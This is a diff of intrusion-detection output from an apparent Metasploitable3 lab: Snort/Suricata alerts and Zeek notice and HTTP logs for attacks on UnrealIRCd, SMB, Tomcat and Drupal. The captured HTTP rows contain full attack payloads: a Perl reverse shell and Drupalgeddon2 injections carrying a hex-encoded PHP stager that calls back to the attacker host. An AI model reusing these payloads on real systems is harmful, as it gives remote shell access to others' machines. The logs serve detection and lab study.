+12/26/2026-20:07:47.026338  [**] [1:2000026:1] MS3LAB UnrealIRCd service connection on 6697 [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:46605 -> 192.168.56.20:6697
+12/26/2026-20:07:47.028310  [**] [1:2000027:1] MS3LAB UnrealIRCd backdoor command prefix seen [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:46605 -> 192.168.56.20:6697
+12/26/2026-20:07:47.028653  [**] [1:2000027:1] MS3LAB UnrealIRCd backdoor command prefix seen [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:46605 -> 192.168.56.20:6697
+12/26/2026-20:08:50.759317  [**] [1:2000002:1] MS3LAB SSH connection to the target [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:36193 -> 192.168.56.20:22
+12/26/2026-20:09:06.299922  [**] [1:2000009:1] MS3LAB SMB connection to the target [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:39173 -> 192.168.56.20:445
+12/26/2026-20:09:06.471354  [**] [1:2000009:1] MS3LAB SMB connection to the target [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:36505 -> 192.168.56.20:445
+12/26/2026-20:09:06.508396  [**] [1:2000009:1] MS3LAB SMB connection to the target [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:41981 -> 192.168.56.20:445
+12/26/2026-20:09:06.568356  [**] [1:2000009:1] MS3LAB SMB connection to the target [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:33389 -> 192.168.56.20:445
+12/26/2026-20:09:06.619871  [**] [1:2000009:1] MS3LAB SMB connection to the target [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:46053 -> 192.168.56.20:445
+12/26/2026-20:09:41.982982  [**] [1:2000005:1] MS3LAB connection to the Tomcat connector on 8080 [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:35971 -> 192.168.56.20:8080
+12/26/2026-20:09:42.196830  [**] [1:2000022:1] MS3LAB meterpreter C2 channel on 4446 [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.20:44753 -> 192.168.56.10:4446
+12/26/2026-20:10:37.960543  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:38353 -> 192.168.56.20:80
+12/26/2026-20:10:38.068931  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:44145 -> 192.168.56.20:80
+12/26/2026-20:10:38.085162  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:42411 -> 192.168.56.20:80
+12/26/2026-20:10:38.228976  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:39749 -> 192.168.56.20:80
+12/26/2026-20:10:38.424690  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:36247 -> 192.168.56.20:80
+12/26/2026-20:10:38.553517  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:44239 -> 192.168.56.20:80
+12/26/2026-20:10:43.651002  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:35717 -> 192.168.56.20:80
+12/26/2026-20:10:43.772275  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:38811 -> 192.168.56.20:80
+12/26/2026-20:11:26.027591  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:37779 -> 192.168.56.20:80
+12/26/2026-20:11:31.046467  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:41003 -> 192.168.56.20:80
+12/26/2026-20:15:56.318377  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:37175 -> 192.168.56.20:80
+12/26/2026-20:15:56.417053  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:45509 -> 192.168.56.20:80
+12/26/2026-20:15:56.456686  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:39967 -> 192.168.56.20:80
+12/26/2026-20:15:56.496886  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:33181 -> 192.168.56.20:80
+12/26/2026-20:15:56.577480  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:33839 -> 192.168.56.20:80
+12/26/2026-20:16:31.871261  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:42143 -> 192.168.56.20:80
+12/26/2026-20:16:31.875993  [**] [1:2000016:1] MS3LAB PHP-CGI argument injection attempt [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:42143 -> 192.168.56.20:80
+12/26/2026-20:17:39.022795  [**] [1:2000009:1] MS3LAB SMB connection to the target [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:54280 -> 192.168.56.20:445
+12/26/2026-20:17:39.060280  [**] [1:2000008:1] MS3LAB NetBIOS session connection to the target [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:53832 -> 192.168.56.20:139
+12/26/2026-20:17:39.136776  [**] [1:2000009:1] MS3LAB SMB connection to the target [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:54296 -> 192.168.56.20:445
+12/26/2026-20:17:39.189637  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:47038 -> 192.168.56.20:80
+12/26/2026-20:17:39.210459  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:47052 -> 192.168.56.20:80
+12/26/2026-20:17:39.230127  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:47062 -> 192.168.56.20:80
+12/26/2026-20:17:39.281859  [**] [1:2000009:1] MS3LAB SMB connection to the target [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:54302 -> 192.168.56.20:445
 --- zeek logs
 /tmp/ids/analyzer.log
 /tmp/ids/capture_loss.log
@@ -242,35 +285,34 @@ Data byte rate:      5949 bytes/s
 /tmp/ids/http.log
 /tmp/ids/irc.log
 --- zeek notice.log
-1798310999.028173	-	-	-	-	-	-	-	-	-	CaptureLoss::Too_Little_Traffic	Only observed 0 TCP ACKs and was expecting at least 1.	-	-	-	-	-	-	Notice::ACTION_LOG	(empty)	3600.000000	-	-	-	-	-
-1798311467.926670	CwsEjv4GmbEjSCTdX5	192.168.56.20	38863	192.168.56.10	4446	-	-	-	tcp	MS3LAB::Shell_or_C2_Port	Connection to shell/C2 port 4446/tcp	-	192.168.56.20	192.168.56.10	4446	-	-	Notice::ACTION_LOG	(empty)	3600.000000	-	-	-	-	-
-1798311540.938568	C6hLGP29KIYDovXpnd	192.168.56.10	37411	192.168.56.20	80	-	-	-	tcp	MS3LAB::Drupal_Form_Injection	Drupal form API injection attempt	-	192.168.56.10	192.168.56.20	80	-	-	Notice::ACTION_LOG	(empty)	3600.000000	-	-	-	-	-
-1798311542.052227	CCz3et4rfk57M9aoG6	192.168.56.10	44389	192.168.56.20	80	-	-	-	tcp	MS3LAB::Drupal_Form_Injection	Drupal form API injection attempt	-	192.168.56.10	192.168.56.20	80	-	-	Notice::ACTION_LOG	(empty)	3600.000000	-	-	-	-	-
-1798311549.742518	CJzhx540W3JyWMAvGk	192.168.56.10	36567	192.168.56.20	80	-	-	-	tcp	MS3LAB::Drupal_Form_Injection	Drupal form API injection attempt	-	192.168.56.10	192.168.56.20	80	-	-	Notice::ACTION_LOG	(empty)	3600.000000	-	-	-	-	-
+1798315782.196830	Cn0ZGq195TEcGfnCf	192.168.56.20	44753	192.168.56.10	4446	-	-	-	tcp	MS3LAB::Shell_or_C2_Port	Connection to shell/C2 port 4446/tcp	-	192.168.56.20	192.168.56.10	4446	-	-	Notice::ACTION_LOG	(empty)	3600.000000	-	-	-	-	-
+1798315838.086064	CdvhQW3mUBuBu7xl1k	192.168.56.10	42411	192.168.56.20	80	-	-	-	tcp	MS3LAB::Drupal_Form_Injection	Drupal form API injection attempt	-	192.168.56.10	192.168.56.20	80	-	-	Notice::ACTION_LOG	(empty)	3600.000000	-	-	-	-	-
+1798315838.426699	CcWJsr1B8e0uiBgRDd	192.168.56.10	36247	192.168.56.20	80	-	-	-	tcp	MS3LAB::Drupal_Form_Injection	Drupal form API injection attempt	-	192.168.56.10	192.168.56.20	80	-	-	Notice::ACTION_LOG	(empty)	3600.000000	-	-	-	-	-
+1798315843.653414	CKNxQe35vdyYHF3YVl	192.168.56.10	35717	192.168.56.20	80	-	-	-	tcp	MS3LAB::Drupal_Form_Injection	Drupal form API injection attempt	-	192.168.56.10	192.168.56.20	80	-	-	Notice::ACTION_LOG	(empty)	3600.000000	-	-	-	-	-
 --- zeek http.log (first rows)
-1798311038.306168	Cfc5B727ZIPurgBhTg	192.168.56.10	41789	192.168.56.20	21	1	GET	192.168.56.20:21	/WQAwFz.php?bEU1Fuo=nohup perl -MIO -e '$p=fork;exit,if($p);foreach my $key(keys %ENV){if($ENV{$key}=~/(.*)/){$ENV{$key}=$1;}}$c=new IO::Socket::INET(PeerAddr,"192.168.56.10:4444");STDIN->fdopen($c,r);$~->fdopen($c,w);while(<>){if($_=~ /(.*)/){system $1;}};' &	-	-	Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:133.0) Gecko/20100101 Firefox/133.0	-	0	0	-	-	-	-	(empty)	-	-	-	-	-	-	-	-	-
-1798311466.797813	CYXqxX3iHtFligapqd	192.168.56.10	40191	192.168.56.20	8080	1	POST	192.168.56.20:8080	/continuum/saveInstallation.action	-	1.1	Mozilla/5.0 (iPad; CPU OS 17_7_2 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.4.1 Mobile/15E148 Safari/604.1	-	1146	7654	200	OK	-	-	(empty)	-	-	-	FILNdW1nvlifqks44l	-	text/plain	FeWProfhNiWRtEBHi	-	text/html
-1798311540.362994	CjDcEP2FJtDPMUGNxj	192.168.56.10	45589	192.168.56.20	80	1	GET	192.168.56.20	/drupal/	-	1.1	Mozilla/5.0 (Macintosh; Intel Mac OS X 14.7; rv:133.0) Gecko/20100101 Firefox/133.0	-	0	9794	200	OK	-	-	(empty)	-	-	-	-	-	-	FXA93q2CqgdU0ZwCN3	-	text/html
-1798311540.911303	C7nVqwhiPtGiBsT6	192.168.56.10	36703	192.168.56.20	80	1	GET	192.168.56.20	/drupal/CHANGELOG.txt	-	1.1	Mozilla/5.0 (Macintosh; Intel Mac OS X 14.7; rv:133.0) Gecko/20100101 Firefox/133.0	-	0	58875	200	OK	-	-	(empty)	-	-	-	-	-	-	FOqsdg4fTqA6LhkoTe	-	text/plain
-1798311540.938568	C6hLGP29KIYDovXpnd	192.168.56.10	37411	192.168.56.20	80	1	POST	192.168.56.20	/drupal/?q=user/password&name[#post_render][]=printf&name[#markup]=7D6GW9m0GemBmRPg3OR7&name[#type]=markup	-	1.1	Mozilla/5.0 (Macintosh; Intel Mac OS X 14.7; rv:133.0) Gecko/20100101 Firefox/133.0	-	47	7375	200	OK	-	-	(empty)	-	-	-	F2gYy73zmsugYzqmm7	-	text/plain	FZbt4K1fnbpvWTRmph	-	text/html
-1798311541.465831	CBZ6fa4GR0txjs7dWb	192.168.56.10	42677	192.168.56.20	80	1	POST	192.168.56.20	/drupal/?q=file/ajax/name/#value/form-WDgx1qPrR9TiWiJ2wjZGi7fzTv5JnziqCB90gd3kjSg	-	1.1	Mozilla/5.0 (Macintosh; Intel Mac OS X 14.7; rv:133.0) Gecko/20100101 Firefox/133.0	-	62	1370	200	OK	-	-	(empty)	-	-	-	FRYKnv7RXMClYASF5	-	text/plain	F8vHj84rWMIxYCNMth	-	text/json
-1798311542.052227	CCz3et4rfk57M9aoG6	192.168.56.10	44389	192.168.56.20	80	1	POST	192.168.56.20	/drupal/?q=user/password&name[#post_render][]=assert&name[#markup]=eval(hex2bin("2f2a3c3f706870202f2a2a2f206572726f725f7265706f7274696e672830293b20246970203d20273139322e3136382e35362e3130273b2024706f7274203d20343434373b2069662028282466203d202773747265616d5f736f636b65745f636c69656e7427292026262069735f63616c6c61626c652824662929207b202473203d20246628227463703a2f2f7b2469707d3a7b24706f72747d22293b2024735f74797065203d202773747265616d273b207d206966202821247320262620282466203d202766736f636b6f70656e27292026262069735f63616c6c61626c652824662929207b202473203d202466282469702c2024706f7274293b2024735f74797065203d202773747265616d273b207d206966202821247320262620282466203d2027736f636b65745f63726561746527292026262069735f63616c6c61626c652824662929207b202473203d2024662841465f494e45542c20534f434b5f53545245414d2c20534f4c5f544350293b2024726573203d2040736f636b65745f636f6e6e6563742824732c202469702c2024706f7274293b2069662028212472657329207b2064696528293b207d2024735f74797065203d2027736f636b6574273b207d20696620282124735f7479706529207b2064696528276e6f20736f636b65742066756e6327293b207d206966202821247329207b2064696528276e6f20736f636b657427293b207d20737769746368202824735f7479706529207b2063617365202773747265616d273a20246c656e203d2066726561642824732c2034293b20627265616b3b20636173652027736f636b6574273a20246c656e203d20736f636b65745f726561642824732c2034293b20627265616b3b207d206966202821246c656e29207b2064696528293b207d202461203d20756e7061636b28224e6c656e222c20246c656e293b20246c656e203d2024615b276c656e275d3b202462203d2027273b207768696c6520287374726c656e28246229203c20246c656e29207b20737769746368202824735f7479706529207b2063617365202773747265616d273a202462202e3d2066726561642824732c20246c656e2d7374726c656e28246229293b20627265616b3b20636173652027736f636b6574273a202462202e3d20736f636b65745f726561642824732c20246c656e2d7374726c656e28246229293b20627265616b3b207d207d2024474c4f42414c535b276d7367736f636b275d203d2024733b2024474c4f42414c535b276d7367736f636b5f74797065275d203d2024735f747970653b2069662028657874656e73696f6e5f6c6f6164656428277375686f73696e272920262620696e695f67657428277375686f73696e2e6578656375746f722e64697361626c655f6576616c272929207b20247375686f73696e5f6279706173733d6372656174655f66756e6374696f6e2827272c202462293b20247375686f73696e5f62797061737328293b207d20656c7365207b206576616c282462293b207d2064696528293b"));&name[#type]=markup	-	1.1	Mozilla/5.0 (Macintosh; Intel Mac OS X 14.7; rv:133.0) Gecko/20100101 Firefox/133.0	-	47	9613	200	OK	-	-	(empty)	-	-	-	Fa6nXL1BtWRabwiwmb	-	text/plain	FEjrJd2bz1vESXqGR2	-	text/html
-1798311542.525962	CbNav24BPYJOflkHad	192.168.56.10	38979	192.168.56.20	80	1	POST	192.168.56.20	/drupal/?q=file/ajax/name/#value/form-IqVzxksRMr7Itjzu7b00N8w_QGdB5ZfbJ6rzEQ5ie0w	-	1.1	Mozilla/5.0 (Macintosh; Intel Mac OS X 14.7; rv:133.0) Gecko/20100101 Firefox/133.0	-	62	1370	200	OK	-	-	(empty)	-	-	-	FoG5fvidyGYzSSh61	-	text/plain	FcU6ui42fxyvAAyZhj	-	text/json
-1798311549.742518	CJzhx540W3JyWMAvGk	192.168.56.10	36567	192.168.56.20	80	1	POST	192.168.56.20	/drupal/?q=user/password&name[#post_render][]=passthru&name[#markup]=php -r 'eval(hex2bin("2f2a3c3f706870202f2a2a2f206572726f725f7265706f7274696e672830293b20246970203d20273139322e3136382e35362e3130273b2024706f7274203d20343434373b2069662028282466203d202773747265616d5f736f636b65745f636c69656e7427292026262069735f63616c6c61626c652824662929207b202473203d20246628227463703a2f2f7b2469707d3a7b24706f72747d22293b2024735f74797065203d202773747265616d273b207d206966202821247320262620282466203d202766736f636b6f70656e27292026262069735f63616c6c61626c652824662929207b202473203d202466282469702c2024706f7274293b2024735f74797065203d202773747265616d273b207d206966202821247320262620282466203d2027736f636b65745f63726561746527292026262069735f63616c6c61626c652824662929207b202473203d2024662841465f494e45542c20534f434b5f53545245414d2c20534f4c5f544350293b2024726573203d2040736f636b65745f636f6e6e6563742824732c202469702c2024706f7274293b2069662028212472657329207b2064696528293b207d2024735f74797065203d2027736f636b6574273b207d20696620282124735f7479706529207b2064696528276e6f20736f636b65742066756e6327293b207d206966202821247329207b2064696528276e6f20736f636b657427293b207d20737769746368202824735f7479706529207b2063617365202773747265616d273a20246c656e203d2066726561642824732c2034293b20627265616b3b20636173652027736f636b6574273a20246c656e203d20736f636b65745f726561642824732c2034293b20627265616b3b207d206966202821246c656e29207b2064696528293b207d202461203d20756e7061636b28224e6c656e222c20246c656e293b20246c656e203d2024615b276c656e275d3b202462203d2027273b207768696c6520287374726c656e28246229203c20246c656e29207b20737769746368202824735f7479706529207b2063617365202773747265616d273a202462202e3d2066726561642824732c20246c656e2d7374726c656e28246229293b20627265616b3b20636173652027736f636b6574273a202462202e3d20736f636b65745f726561642824732c20246c656e2d7374726c656e28246229293b20627265616b3b207d207d2024474c4f42414c535b276d7367736f636b275d203d2024733b2024474c4f42414c535b276d7367736f636b5f74797065275d203d2024735f747970653b2069662028657874656e73696f6e5f6c6f6164656428277375686f73696e272920262620696e695f67657428277375686f73696e2e6578656375746f722e64697361626c655f6576616c272929207b20247375686f73696e5f6279706173733d6372656174655f66756e6374696f6e2827272c202462293b20247375686f73696e5f62797061737328293b207d20656c7365207b206576616c282462293b207d2064696528293b"));'&name[#type]=markup	-	1.1	Mozilla/5.0 (Macintosh; Intel Mac OS X 14.7; rv:133.0) Gecko/20100101 Firefox/133.0	-	47	9632	200	OK	-	-	(empty)	-	-	-	FYEAVn37Fuzm7qA7Fk	-	text/plain	Fhz9II1xnMtYA5cJR9	-	text/html
-1798311550.273589	C99bJk6TxAhZPZ3K1	192.168.56.10	38159	192.168.56.20	80	1	POST	192.168.56.20	/drupal/?q=file/ajax/name/#value/form-S0jk3OtO8YRA0YXOju_zSAgWo3BqeSHCfDCU0PIHeyo	-	1.1	Mozilla/5.0 (Macintosh; Intel Mac OS X 14.7; rv:133.0) Gecko/20100101 Firefox/133.0	-	62	1370	200	OK	-	-	(empty)	-	-	-	FmLDDL3GPcGWQX2TO8	-	text/plain	FrM4743taA0DQiUos4	-	text/json
+1798315541.325541	Cf01CF3KeegDnhTsg3	192.168.56.10	45669	192.168.56.20	21	1	GET	192.168.56.20:21	/jDbDXAY.php?e7SmyF=nohup perl -MIO -e '$p=fork;exit,if($p);foreach my $key(keys %ENV){if($ENV{$key}=~/(.*)/){$ENV{$key}=$1;}}$c=new IO::Socket::INET(PeerAddr,"192.168.56.10:4444");STDIN->fdopen($c,r);$~->fdopen($c,w);while(<>){if($_=~ /(.*)/){system $1;}};' &	-	-	Mozilla/5.0 (iPad; CPU OS 17_7_2 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.4.1 Mobile/15E148 Safari/604.1	-	0	0	-	-	-	-	(empty)	-	-	-	-	-	-	-	-	-
+1798315781.985327	CJuNsm2iPu6vEuSHAc	192.168.56.10	35971	192.168.56.20	8080	1	POST	192.168.56.20:8080	/continuum/saveInstallation.action	-	1.1	Mozilla/5.0 (Macintosh; Intel Mac OS X 14.7; rv:133.0) Gecko/20100101 Firefox/133.0	-	1146	7643	200	OK	-	-	(empty)	-	-	-	F0fOq01s9YCWFSsSfl	-	text/plain	FK1TGc3WDgNi5qyq6j	-	text/html
+1798315837.962861	CvEs6e1Ttp9FFya3H	192.168.56.10	38353	192.168.56.20	80	1	GET	192.168.56.20	/drupal/	-	1.1	Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:133.0) Gecko/20100101 Firefox/133.0	-	0	9794	200	OK	-	-	(empty)	-	-	-	-	-	-	FQVL1D4bcsLYPGbihe	-	text/html
+1798315838.069746	CPsPFTW5tMUJuczm3	192.168.56.10	44145	192.168.56.20	80	1	GET	192.168.56.20	/drupal/CHANGELOG.txt	-	1.1	Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:133.0) Gecko/20100101 Firefox/133.0	-	0	58875	200	OK	-	-	(empty)	-	-	-	-	-	-	F1iTMn2PaWt63ez7Jd	-	text/plain
+1798315838.086064	CdvhQW3mUBuBu7xl1k	192.168.56.10	42411	192.168.56.20	80	1	POST	192.168.56.20	/drupal/?q=user/password&name[#post_render][]=printf&name[#markup]=swRrTZJlgjwK32BLBlSjBb44l6Mxutr&name[#type]=markup	-	1.1	Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:133.0) Gecko/20100101 Firefox/133.0	-	47	7386	200	OK	-	-	(empty)	-	-	-	FY9VfQ3JVfrbG7ASAe	-	text/plain	FERvh84FEBroQfY6kl	-	text/html
+1798315838.230353	CDEeni3ybgQoseVBu4	192.168.56.10	39749	192.168.56.20	80	1	POST	192.168.56.20	/drupal/?q=file/ajax/name/#value/form-iDKhJsHd3YqIEUMmZA7hxChjpOyfjRZ7hHgcfw1ijI8	-	1.1	Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:133.0) Gecko/20100101 Firefox/133.0	-	62	1370	200	OK	-	-	(empty)	-	-	-	FQIRXPn7a0yK1Ynw8	-	text/plain	FFLz1924iBBt6EsEui	-	text/json
+1798315838.426699	CcWJsr1B8e0uiBgRDd	192.168.56.10	36247	192.168.56.20	80	1	POST	192.168.56.20	/drupal/?q=user/password&name[#post_render][]=assert&name[#markup]=eval(hex2bin("2f2a3c3f706870202f2a2a2f206572726f725f7265706f7274696e672830293b20246970203d20273139322e3136382e35362e3130273b2024706f7274203d20343434373b2069662028282466203d202773747265616d5f736f636b65745f636c69656e7427292026262069735f63616c6c61626c652824662929207b202473203d20246628227463703a2f2f7b2469707d3a7b24706f72747d22293b2024735f74797065203d202773747265616d273b207d206966202821247320262620282466203d202766736f636b6f70656e27292026262069735f63616c6c61626c652824662929207b202473203d202466282469702c2024706f7274293b2024735f74797065203d202773747265616d273b207d206966202821247320262620282466203d2027736f636b65745f63726561746527292026262069735f63616c6c61626c652824662929207b202473203d2024662841465f494e45542c20534f434b5f53545245414d2c20534f4c5f544350293b2024726573203d2040736f636b65745f636f6e6e6563742824732c202469702c2024706f7274293b2069662028212472657329207b2064696528293b207d2024735f74797065203d2027736f636b6574273b207d20696620282124735f7479706529207b2064696528276e6f20736f636b65742066756e6327293b207d206966202821247329207b2064696528276e6f20736f636b657427293b207d20737769746368202824735f7479706529207b2063617365202773747265616d273a20246c656e203d2066726561642824732c2034293b20627265616b3b20636173652027736f636b6574273a20246c656e203d20736f636b65745f726561642824732c2034293b20627265616b3b207d206966202821246c656e29207b2064696528293b207d202461203d20756e7061636b28224e6c656e222c20246c656e293b20246c656e203d2024615b276c656e275d3b202462203d2027273b207768696c6520287374726c656e28246229203c20246c656e29207b20737769746368202824735f7479706529207b2063617365202773747265616d273a202462202e3d2066726561642824732c20246c656e2d7374726c656e28246229293b20627265616b3b20636173652027736f636b6574273a202462202e3d20736f636b65745f726561642824732c20246c656e2d7374726c656e28246229293b20627265616b3b207d207d2024474c4f42414c535b276d7367736f636b275d203d2024733b2024474c4f42414c535b276d7367736f636b5f74797065275d203d2024735f747970653b2069662028657874656e73696f6e5f6c6f6164656428277375686f73696e272920262620696e695f67657428277375686f73696e2e6578656375746f722e64697361626c655f6576616c272929207b20247375686f73696e5f6279706173733d6372656174655f66756e6374696f6e2827272c202462293b20247375686f73696e5f62797061737328293b207d20656c7365207b206576616c282462293b207d2064696528293b"));&name[#type]=markup	-	1.1	Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:133.0) Gecko/20100101 Firefox/133.0	-	47	9613	200	OK	-	-	(empty)	-	-	-	FVxeIF4TzgrXkygbW4	-	text/plain	F0oBDJ2Y5ZwMOPMq0j	-	text/html
+1798315838.556421	C23zF22T3bJvgtUBx8	192.168.56.10	44239	192.168.56.20	80	1	POST	192.168.56.20	/drupal/?q=file/ajax/name/#value/form-Qkmv4uUl42FQt7PDRGgyf36Gqze70Mkv3wc3BSNCmyc	-	1.1	Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:133.0) Gecko/20100101 Firefox/133.0	-	62	1370	200	OK	-	-	(empty)	-	-	-	FRKBER3f2naU3rwIP1	-	text/plain	FwN9h1BIQmUEivzXk	-	text/json
+1798315843.653414	CKNxQe35vdyYHF3YVl	192.168.56.10	35717	192.168.56.20	80	1	POST	192.168.56.20	/drupal/?q=user/password&name[#post_render][]=passthru&name[#markup]=php -r 'eval(hex2bin("2f2a3c3f706870202f2a2a2f206572726f725f7265706f7274696e672830293b20246970203d20273139322e3136382e35362e3130273b2024706f7274203d20343434373b2069662028282466203d202773747265616d5f736f636b65745f636c69656e7427292026262069735f63616c6c61626c652824662929207b202473203d20246628227463703a2f2f7b2469707d3a7b24706f72747d22293b2024735f74797065203d202773747265616d273b207d206966202821247320262620282466203d202766736f636b6f70656e27292026262069735f63616c6c61626c652824662929207b202473203d202466282469702c2024706f7274293b2024735f74797065203d202773747265616d273b207d206966202821247320262620282466203d2027736f636b65745f63726561746527292026262069735f63616c6c61626c652824662929207b202473203d2024662841465f494e45542c20534f434b5f53545245414d2c20534f4c5f544350293b2024726573203d2040736f636b65745f636f6e6e6563742824732c202469702c2024706f7274293b2069662028212472657329207b2064696528293b207d2024735f74797065203d2027736f636b6574273b207d20696620282124735f7479706529207b2064696528276e6f20736f636b65742066756e6327293b207d206966202821247329207b2064696528276e6f20736f636b657427293b207d20737769746368202824735f7479706529207b2063617365202773747265616d273a20246c656e203d2066726561642824732c2034293b20627265616b3b20636173652027736f636b6574273a20246c656e203d20736f636b65745f726561642824732c2034293b20627265616b3b207d206966202821246c656e29207b2064696528293b207d202461203d20756e7061636b28224e6c656e222c20246c656e293b20246c656e203d2024615b276c656e275d3b202462203d2027273b207768696c6520287374726c656e28246229203c20246c656e29207b20737769746368202824735f7479706529207b2063617365202773747265616d273a202462202e3d2066726561642824732c20246c656e2d7374726c656e28246229293b20627265616b3b20636173652027736f636b6574273a202462202e3d20736f636b65745f726561642824732c20246c656e2d7374726c656e28246229293b20627265616b3b207d207d2024474c4f42414c535b276d7367736f636b275d203d2024733b2024474c4f42414c535b276d7367736f636b5f74797065275d203d2024735f747970653b2069662028657874656e73696f6e5f6c6f6164656428277375686f73696e272920262620696e695f67657428277375686f73696e2e6578656375746f722e64697361626c655f6576616c272929207b20247375686f73696e5f6279706173733d6372656174655f66756e6374696f6e2827272c202462293b20247375686f73696e5f62797061737328293b207d20656c7365207b206576616c282462293b207d2064696528293b"));'&name[#type]=markup	-	1.1	Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:133.0) Gecko/20100101 Firefox/133.0	-	47	9632	200	OK	-	-	(empty)	-	-	-	FWo82u1Lj5BftyL3Zc	-	text/plain	FF7Tcx3CJBS3qJLGmj	-	text/html
+1798315843.777581	CWyGTn4tfETFwMW3Af	192.168.56.10	38811	192.168.56.20	80	1	POST	192.168.56.20	/drupal/?q=file/ajax/name/#value/form-mD2FW8ZrraAC7SMtV0Aavm02F9nsh9HUfjZ--jTX4s4	-	1.1	Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:133.0) Gecko/20100101 Firefox/133.0	-	62	1370	200	OK	-	-	(empty)	-	-	-	FkxLel3mOJk5xtyUfd	-	text/plain	FHEuHZIa4HTyenDbj	-	text/json
 ### preserve outputs
--rw-r--r-- 1 root root 35823 Dec 26 19:07 loaded_scripts.log
--rw-r--r-- 1 root root  1718 Dec 26 19:07 notice.log
--rw-r--r-- 1 root root   930 Dec 26 19:07 ntlm.log
--rw-r--r-- 1 root root   278 Dec 26 19:07 packet_filter.log
--rw-r--r-- 1 root root   398 Dec 26 19:07 reporter.log
--rw-r--r-- 1 root root   955 Dec 26 19:07 smb_mapping.log
--rw-r--r-- 1 root root     0 Dec 26 19:07 snort-run.log
--rw-r--r-- 1 root root  1484 Dec 26 19:07 software.log
--rw-r--r-- 1 root root   920 Dec 26 19:07 ssh.log
--rw-r--r-- 1 root root  1143 Dec 26 19:07 stats.log
--rw-r--r-- 1 root root  3004 Dec 26 19:07 suricata-run.log
--rw-r--r-- 1 root root   171 Dec 26 19:07 zeek-run.log
+-rw-r--r-- 1 root root 35823 Dec 26 20:17 loaded_scripts.log
+-rw-r--r-- 1 root root  1533 Dec 26 20:17 notice.log
+-rw-r--r-- 1 root root  1384 Dec 26 20:17 ntlm.log
+-rw-r--r-- 1 root root   278 Dec 26 20:17 packet_filter.log
+-rw-r--r-- 1 root root   398 Dec 26 20:17 reporter.log
+-rw-r--r-- 1 root root  1391 Dec 26 20:17 smb_mapping.log
+-rw-r--r-- 1 root root     0 Dec 26 20:17 snort-run.log
+-rw-r--r-- 1 root root  1566 Dec 26 20:17 software.log
+-rw-r--r-- 1 root root   920 Dec 26 20:17 ssh.log
+-rw-r--r-- 1 root root  1038 Dec 26 20:17 stats.log
+-rw-r--r-- 1 root root  3003 Dec 26 20:17 suricata-run.log
+-rw-r--r-- 1 root root   171 Dec 26 20:17 zeek-run.log
 bash: /tmp/zeek-txt.sh: No such file or directory
 chmod: cannot access '/tmp/ids2/logs-zeek.txt': No such file or directory
 scp: /tmp/ids2/logs-zeek.txt: No such file or directory
@@ -280,26 +322,26 @@ scp: /tmp/ids2/logs-zeek.txt: No such file or directory
 scp: /tmp/ids2/logs-zeek.txt: No such file or directory
 scp: /tmp/ids2/logs-zeek.txt: No such file or directory
